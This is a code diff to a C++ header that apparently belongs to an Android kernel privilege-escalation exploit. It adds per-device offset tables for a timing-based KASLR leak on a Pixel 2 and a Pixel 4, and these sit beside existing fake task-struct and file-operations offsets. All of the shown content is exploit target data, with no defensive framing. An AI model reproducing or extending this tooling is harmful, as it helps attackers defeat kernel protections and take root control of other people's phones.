@@ -27,6 +27,14 @@ namespace lsprivilege::kernel {
         size_t release_off;
     };
 
+    /* Kernel-image mapped/init-hole/mapped slot template for the EL0
+     * fault-latency KASLR leak (used by the 4.4 Pixel 2 path). */
+    struct KaslrTimingGeometry {
+        uint32_t mapped_prefix_slots;
+        uint32_t unmapped_hole_slots;
+        uint32_t mapped_suffix_slots;
+    };
+
     struct TargetAbiGeometry {
         bool is_linux_4_4;
         size_t mm_struct_stride;
@@ -38,6 +46,7 @@ namespace lsprivilege::kernel {
         int32_t default_waiter_off;
         FakeTaskGeometry fake_task;
         FileOpsGeometry fops;
+        KaslrTimingGeometry kaslr_timing;
     };
 
     inline constexpr TargetAbiGeometry PIXEL2_ABI{
@@ -51,6 +60,7 @@ namespace lsprivilege::kernel {
             0xf8,
             FakeTaskGeometry{0x30, 0x70, 0x78, 0x3b0, 0x854, 0x860, 0, 0x870},
             FileOpsGeometry{0x40, 0x48, 0x50, 0x58, 0x68},
+            KaslrTimingGeometry{12, 5, 3},
     };
 
     inline constexpr TargetAbiGeometry PIXEL4_ABI{
@@ -64,6 +74,7 @@ namespace lsprivilege::kernel {
             0xb0,
             FakeTaskGeometry{0x60, 0xa0, 0xa8, 0x350, 0x82c, 0x838, 0x848, 0x850},
             FileOpsGeometry{0x48, 0x50, 0x58, 0x60, 0x70},
+            KaslrTimingGeometry{0, 0, 0},
     };
 } // namespace lsprivilege::kernel
 
